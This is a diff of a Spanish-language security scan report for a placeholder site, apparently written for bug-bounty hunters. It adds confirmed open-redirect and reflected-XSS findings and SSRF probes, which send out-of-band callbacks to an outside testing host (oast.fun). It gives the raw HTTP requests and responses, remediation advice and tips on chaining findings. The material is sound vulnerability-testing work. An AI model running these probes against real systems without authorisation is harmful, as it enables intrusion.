@@ -192,8 +192,8 @@ _Nota:_ Útil para subir el impacto de un XSS (robo de sesión). Solo, suele ser
 - URL final: `https://www.ejemplo.com/`
 - Estado HTTP: 200
 - Fecha: 2026-12-12T02:56:41.546133+00:00
-- Requests enviados: 10
-- Puntaje de riesgo orientativo: 4/100
+- Requests enviados: 18
+- Puntaje de riesgo orientativo: 30/100
 - TLS: TLSv1.3, vence en 74 días
 
 ### Tecnologías
@@ -244,7 +244,110 @@ GET https://www.ejemplo.com/static/app.js  [script]
 
 </details>
 
+### Verificación (Fase 3)
+
+- Pruebas: 7 · requests: 8
+- Endpoint OOB: `c0ffee1234.oast.fun`
+
+| Resultado | Clase | Parámetro | Payload |
+|---|---|---|---|
+| CONFIRMADO | open redirect | `next` | `https://example.com/shpb732e66f723` |
+| no confirmado | open redirect | `url` | `//example.com/shpb6e88a43587` |
+| CONFIRMADO | reflejado (XSS) | `q` | `shpb351be684c4"'<>shpb351be684c4` |
+| no confirmado | reflejado (XSS) | `next` | `shpbef76eb27b9"'<>shpbef76eb27b9` |
+| no confirmado | reflejado (XSS) | `url` | `shpb6d352f5ac0"'<>shpb6d352f5ac0` |
+| pendiente OOB | SSRF | `next` | `https://shpbd1584acee3.c0ffee1234.oast.fun/shpbd1584acee3` |
+| pendiente OOB | SSRF | `url` | `https://shpb9b366f1129.c0ffee1234.oast.fun/shpb9b366f1129` |
+
+#### Tokens OOB para cruzar con tu cliente
+
+- `shpbd1584acee3` -> `next` en `https://www.ejemplo.com/login?next=/cuenta`
+- `shpb9b366f1129` -> `url` en `https://www.ejemplo.com/go?url=https://www.ejemplo.com/promo`
+
+#### Evidencia: open redirect en `next`
+
+**Por qué cuenta:** El servidor respondió 302 con Location: https://example.com/shpb732e66f723, o sea que manda al navegador a example.com, un dominio que elegimos nosotros. La redirección no se siguió.
+
+Request:
+
+```http
+GET /login?next=https%3A%2F%2Fexample.com%2Fshpb732e66f723 HTTP/1.1
+Host: www.ejemplo.com
+```
+
+Respuesta:
+
+```http
+HTTP/1.1 302 Found
+Location: https://example.com/shpb732e66f723
+```
+
+#### Evidencia: reflejado (XSS) en `q`
+
+**Por qué cuenta:** El marcador volvió en contexto html y los caracteres "'<> llegaron sin escapar. En ese contexto alcanza con < y > para salir del texto e inyectar HTML/JS. Falta demostrar ejecución a mano (por ejemplo un print() en tu navegador) antes de reportar.
+
+Request:
+
+```http
+GET /buscar?q=shpb351be684c4%22%27%3C%3Eshpb351be684c4 HTTP/1.1
+Host: www.ejemplo.com
+```
+
+Respuesta:
+
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+```
+
+Fragmento:
+
+```html
+l><body><h1>Resultados</h1><p>Buscaste: shpb351be684c4"'<>shpb351be684c4</p></body></html>
+```
+
 ### Hallazgos
+
+#### [MEDIUM] Open redirect confirmado en 'next'
+
+**VRT sugerida:** Unvalidated Redirects and Forwards > Open Redirect > GET-Based  
+**¿Reportable solo?:** sí
+
+El servidor respondió 302 con Location: https://example.com/shpb732e66f723, o sea que manda al navegador a example.com, un dominio que elegimos nosotros. La redirección no se siguió.
+
+```
+GET /login?next=https%3A%2F%2Fexample.com%2Fshpb732e66f723 HTTP/1.1
+Host: www.ejemplo.com
+
+HTTP/1.1 302 Found
+Location: https://example.com/shpb732e66f723
+```
+
+**Recomendación:** Validar el destino contra una lista de permitidos o aceptar solo rutas relativas.
+
+_Nota:_ Muchos programas lo pagan poco solo; vale mucho más encadenado (robo de token OAuth, bypass de filtros SSRF).
+
+#### [MEDIUM] Reflejo sin escapar en 'q' (html)
+
+**VRT sugerida:** Cross-Site Scripting (XSS) > Reflected > Non-Self  
+**¿Reportable solo?:** no, usalo como pista o para encadenar
+
+El marcador volvió en contexto html y los caracteres "'<> llegaron sin escapar. En ese contexto alcanza con < y > para salir del texto e inyectar HTML/JS. Falta demostrar ejecución a mano (por ejemplo un print() en tu navegador) antes de reportar.
+
+```
+GET /buscar?q=shpb351be684c4%22%27%3C%3Eshpb351be684c4 HTTP/1.1
+Host: www.ejemplo.com
+
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+
+Fragmento de la respuesta:
+l><body><h1>Resultados</h1><p>Buscaste: shpb351be684c4"'<>shpb351be684c4</p></body></html>
+```
+
+**Recomendación:** Codificar la salida según el contexto y sumar una CSP estricta.
+
+_Nota:_ Es XSS reportable cuando muestres ejecución en el navegador con un payload mínimo.
 
 #### [INFO] robots.txt menciona rutas que parecen sensibles
 
@@ -308,3 +411,45 @@ q (html) https://www.ejemplo.com/buscar?q=zapatillas
 **Recomendación:** Codificar la salida según el contexto (HTML, atributo, JS).
 
 _Nota:_ Pista para la Fase 3. No es XSS hasta que se demuestre ejecución.
+
+#### [INFO] SSRF por confirmar en 'next' (token shpbd1584acee3)
+
+**VRT sugerida:** Server Security Misconfiguration > Server-Side Request Forgery (SSRF)  
+**¿Reportable solo?:** no, usalo como pista o para encadenar
+
+Se envió el callback con el token shpbd1584acee3. Buscalo en tu cliente OOB (interactsh / Collaborator): si ves una consulta DNS o HTTP con ese token desde una IP del objetivo, el servidor fue a buscar la URL y el SSRF queda confirmado. Si solo hay DNS, es un SSRF ciego de menor impacto.
+
+```
+GET /login?next=https%3A%2F%2Fshpbd1584acee3.c0ffee1234.oast.fun%2Fshpbd1584acee3 HTTP/1.1
+Host: www.ejemplo.com
+
+HTTP/1.1 302 Found
+Location: https://shpbd1584acee3.c0ffee1234.oast.fun/shpbd1584acee3
+
+Callback enviado: https://shpbd1584acee3.c0ffee1234.oast.fun/shpbd1584acee3
+```
+
+**Recomendación:** Si se confirma: allowlist de destinos, bloquear rangos internos y metadata.
+
+_Nota:_ No pidas metadata ni servicios internos sin permiso explícito del programa.
+
+#### [INFO] SSRF por confirmar en 'url' (token shpb9b366f1129)
+
+**VRT sugerida:** Server Security Misconfiguration > Server-Side Request Forgery (SSRF)  
+**¿Reportable solo?:** no, usalo como pista o para encadenar
+
+Se envió el callback con el token shpb9b366f1129. Buscalo en tu cliente OOB (interactsh / Collaborator): si ves una consulta DNS o HTTP con ese token desde una IP del objetivo, el servidor fue a buscar la URL y el SSRF queda confirmado. Si solo hay DNS, es un SSRF ciego de menor impacto.
+
+```
+GET /go?url=https%3A%2F%2Fshpb9b366f1129.c0ffee1234.oast.fun%2Fshpb9b366f1129 HTTP/1.1
+Host: www.ejemplo.com
+
+HTTP/1.1 302 Found
+Location: /
+
+Callback enviado: https://shpb9b366f1129.c0ffee1234.oast.fun/shpb9b366f1129
+```
+
+**Recomendación:** Si se confirma: allowlist de destinos, bloquear rangos internos y metadata.
+
+_Nota:_ No pidas metadata ni servicios internos sin permiso explícito del programa.
